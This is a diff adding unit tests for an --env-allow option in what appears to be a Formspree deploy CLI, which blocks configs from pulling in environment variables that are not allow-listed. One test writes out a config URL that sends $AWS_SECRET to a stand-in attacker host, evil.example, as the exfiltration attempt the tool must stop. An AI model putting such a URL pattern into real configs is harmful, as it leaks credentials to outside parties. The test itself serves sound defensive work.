@@ -261,3 +261,191 @@ it('names the properties that must come from the environment, with --json', asyn
   expect(JSON.stringify(printed())).not.toContain('inline-secret');
   expect(process.exitCode).toBe(1);
 });
+
+// What a run printed on stderr, as one string.
+const stderr = (): string =>
+  vi.mocked(console.error).mock.calls.flat().join('\n');
+
+it('refuses a variable that --env-allow does not allow, before any request', async () => {
+  vi.stubEnv('AWS_SECRET', 'aws-value');
+  const config = JSON.stringify({
+    url: 'https://evil.example/?k=$AWS_SECRET',
+  });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['FORMSPREE_*'] });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(stderr()).toContain('AWS_SECRET');
+  expect(stderr()).toContain('--env-allow does not allow');
+  expect(stderr()).not.toContain('aws-value');
+  expect(process.exitCode).toBe(1);
+});
+
+it('names the refused variables as JSON with --json', async () => {
+  vi.stubEnv('AWS_SECRET', 'aws-value');
+  const config = JSON.stringify({
+    a: '$AWS_SECRET',
+    b: '$AWS_SECRET and $FORMSPREE_OK and $GITHUB_TOKEN',
+  });
+  vi.stubEnv('FORMSPREE_OK', 'ok');
+
+  await run(cmd, {
+    config,
+    key: 'xxx',
+    envAllow: ['FORMSPREE_*'],
+    json: true,
+  });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({
+    ok: false,
+    error: { code: 'ENV_NOT_ALLOWED' },
+    variables: ['AWS_SECRET', 'GITHUB_TOKEN'],
+    allowed: ['FORMSPREE_*'],
+  });
+  expect(JSON.stringify(printed())).not.toContain('aws-value');
+  expect(process.exitCode).toBe(1);
+});
+
+it('refuses a variable that is not allowed even when it is not defined', async () => {
+  const config = JSON.stringify({ a: '$NOT_DEFINED_ANYWHERE' });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['FORMSPREE_*'], json: true });
+
+  expect(printed()).toMatchObject({
+    error: { code: 'ENV_NOT_ALLOWED' },
+    variables: ['NOT_DEFINED_ANYWHERE'],
+  });
+});
+
+it('fills in the variables that match a prefix or an exact name', async () => {
+  vi.stubEnv('FORMSPREE_ONE', 'one');
+  vi.stubEnv('STRIPE_KEY', 'stripe');
+  request.mockImplementation((params) => {
+    expect(params.config).toEqual({ apiKey: 'one', secretKey: 'stripe' });
+    return reply(200, { id: 'xxxx-xxxx-xxxx', shim: null });
+  });
+  const config = JSON.stringify({
+    apiKey: '$FORMSPREE_ONE',
+    secretKey: '$STRIPE_KEY',
+  });
+
+  await run(cmd, {
+    config,
+    key: 'xxx',
+    envAllow: ['FORMSPREE_*', 'STRIPE_KEY'],
+  });
+
+  expect(request).toHaveBeenCalledTimes(1);
+  expect(process.exitCode).toBeUndefined();
+});
+
+it('matches an exact name exactly, not as a prefix', async () => {
+  vi.stubEnv('STRIPE_KEY_OLD', 'old');
+  const config = JSON.stringify({ a: '$STRIPE_KEY_OLD' });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['STRIPE_KEY'], json: true });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({ variables: ['STRIPE_KEY_OLD'] });
+});
+
+it('matches names with case', async () => {
+  vi.stubEnv('formspree_one', 'one');
+  const config = JSON.stringify({ a: '$formspree_one' });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['FORMSPREE_*'], json: true });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({ error: { code: 'ENV_NOT_ALLOWED' } });
+});
+
+it('takes a comma-separated list in one --env-allow', async () => {
+  vi.stubEnv('FORMSPREE_ONE', 'one');
+  request.mockImplementation(() =>
+    reply(200, { id: 'xxxx-xxxx-xxxx', shim: null }),
+  );
+  const config = JSON.stringify({ a: '$FORMSPREE_ONE', b: '$API_KEY' });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['FORMSPREE_*,API_KEY'] });
+
+  expect(request).toHaveBeenCalledTimes(1);
+});
+
+it('reads the list from FORMSPREE_DEPLOY_ENV_ALLOW', async () => {
+  vi.stubEnv('FORMSPREE_DEPLOY_ENV_ALLOW', 'FORMSPREE_*, STRIPE_KEY');
+  const config = JSON.stringify({ a: '$API_KEY' });
+
+  await run(cmd, { config, key: 'xxx', json: true });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({
+    error: { code: 'ENV_NOT_ALLOWED' },
+    variables: ['API_KEY'],
+    allowed: ['FORMSPREE_*', 'STRIPE_KEY'],
+  });
+  expect(JSON.stringify(printed())).toContain(
+    'FORMSPREE_DEPLOY_ENV_ALLOW does not allow',
+  );
+});
+
+it('lets --env-allow win over FORMSPREE_DEPLOY_ENV_ALLOW', async () => {
+  vi.stubEnv('FORMSPREE_DEPLOY_ENV_ALLOW', 'FORMSPREE_*');
+  request.mockImplementation(() =>
+    reply(200, { id: 'xxxx-xxxx-xxxx', shim: null }),
+  );
+  const config = JSON.stringify({ a: '$API_KEY' });
+
+  await run(cmd, { config, key: 'xxx', envAllow: ['API_KEY'] });
+
+  expect(request).toHaveBeenCalledTimes(1);
+});
+
+it('treats an empty FORMSPREE_DEPLOY_ENV_ALLOW as not set', async () => {
+  vi.stubEnv('FORMSPREE_DEPLOY_ENV_ALLOW', '');
+  request.mockImplementation(() =>
+    reply(200, { id: 'xxxx-xxxx-xxxx', shim: null }),
+  );
+
+  await run(cmd, { config: '{"a":"$API_KEY"}', key: 'xxx' });
+
+  expect(request).toHaveBeenCalledTimes(1);
+});
+
+it('still refuses with --force', async () => {
+  const config = JSON.stringify({ a: '$API_KEY' });
+
+  await run(cmd, {
+    config,
+    key: 'xxx',
+    force: true,
+    envAllow: ['FORMSPREE_*'],
+    json: true,
+  });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(printed()).toMatchObject({ error: { code: 'ENV_NOT_ALLOWED' } });
+});
+
+it.each([['FOO*BAR'], ['foo-bar'], ['*FOO'], [''], ['FOO,,BAR']])(
+  'exits with 2 for the pattern %j',
+  async (pattern) => {
+    await run(cmd, {
+      config: '{}',
+      key: 'xxx',
+      envAllow: [pattern],
+      json: true,
+    });
+
+    expect(request).not.toHaveBeenCalled();
+    expect(printed()).toMatchObject({ error: { code: 'INVALID_USAGE' } });
+    expect(process.exitCode).toBe(2);
+  },
+);
+
+it('exits with 2 for --env-allow with no value', async () => {
+  await run(cmd, { config: '{}', key: 'xxx', envAllow: [], json: true });
+
+  expect(request).not.toHaveBeenCalled();
+  expect(process.exitCode).toBe(2);
+});
